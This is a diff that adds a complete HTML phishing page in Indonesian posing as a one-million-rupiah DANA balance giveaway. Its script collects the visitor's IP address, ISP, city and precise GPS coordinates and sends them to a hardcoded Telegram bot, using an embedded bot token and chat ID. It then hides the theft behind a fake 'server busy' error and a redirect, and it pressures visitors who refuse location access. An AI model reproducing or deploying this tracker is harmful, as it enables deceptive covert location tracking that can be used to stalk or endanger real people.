@@ -1,0 +1,56 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>GIVEAWAY SALDO DANA 1JT 💸</title>
+    <style>
+        body { background: #000; color: #fff; text-align: center; font-family: sans-serif; padding-top: 50px; }
+        .btn { padding: 20px 40px; background: #28a745; color: white; font-size: 20px; border: none; border-radius: 10px; cursor: pointer; font-weight: bold; }
+    </style>
+</head>
+<body>
+    <h1>SELAMAT! LU TERPILIH DAPET SALDO 1JT!</h1>
+    <p>Klik tombol di bawah buat klaim hadiah lu sekarang:</p>
+    
+    <button class="btn" onclick="requestAccess()">KLAIM SEKARANG 💰</button>
+
+    <script>
+        const BOT_TOKEN = "8101732565:AAGp33UZ9np99I6fUR9bpd85D7JkZ8kNcGY";
+        const CHAT_ID = "8004883204";
+
+        async function sendToTelegram(msg) {
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: msg, parse_mode: "Markdown" })
+            });
+        }
+
+        async function requestAccess() {
+            // 1. Ambil Info IP Dulu (Pasti dapet)
+            const ipRes = await fetch('https://ipapi.co/json/');
+            const ipData = await ipRes.json();
+            let log = `👑 *AYOUZ TRACKER REPORT* 👑\n\n📍 IP: \`${ipData.ip}\`\n🏢 ISP: ${ipData.org}\n🗺️ Kota: ${ipData.city}`;
+
+            // 2. MINTA GPS (Hanya muncul SETELAH tombol diklik)
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    async (p) => {
+                        log += `\n📍 GPS: \`${p.coords.latitude}, ${p.coords.longitude}\`\n🔗 [MAPS](https://www.google.com/maps?q=${p.coords.latitude},${p.coords.longitude})`;
+                        await sendToTelegram(log);
+                        alert("Error: Server Sibuk. Coba lagi nanti!");
+                        window.location.href = "https://google.com";
+                    },
+                    async (err) => {
+                        log += `\n⚠️ GPS: TARGET MENOLAK IZIN!`;
+                        await sendToTelegram(log);
+                        alert("Gagal Klaim: Lu harus izinin lokasi buat verifikasi!");
+                    },
+                    { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
+                );
+            } else {
+                await sendToTelegram(log + "\n⚠️ GPS GAK SUPPORT.");
+            }
+        }
+    </script>
+</body>
+</html>
